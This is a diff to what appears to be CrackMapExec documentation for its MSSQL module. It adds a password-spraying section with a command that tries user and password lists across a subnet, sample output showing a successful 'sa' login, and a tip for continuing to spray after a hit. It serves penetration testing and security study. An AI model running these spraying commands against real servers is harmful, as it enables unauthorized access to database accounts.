@@ -41,6 +41,22 @@ MSSQL       10.10.10.52     1433   None             [+] admin:m$$ql_S@_P@ssW0rd!
 #~ cme mssql 10.10.10.52 -u admin -p 'm$$ql_S@_P@ssW0rd!' -a normal --port 1434
 ```
 
+### Password spraying (without bruteforce)
+
+```
+#~ cme mssql 192.168.1.0/24 -u userfile -p passwordfile --no-bruteforce
+```
+
+Expected Results:
+
+```
+MSSQL       10.10.10.59     1433   None             [-] ERROR(TALLY): Line 1: Login failed for user 'test1'.
+MSSQL       10.10.10.59     1433   None             [+] sa:password (Pwn3d!)
+```
+
+**Note**: By default CME will exit after a successful login is found. Using the `--continue-on-success` flag will continue spraying even after a valid password is found. Usefull for spraying a single password against a large user list.
+
+
 --------------------------------------------------------------------------------------------------------------------------------------------------------
 
 ## Execute MSSQL command
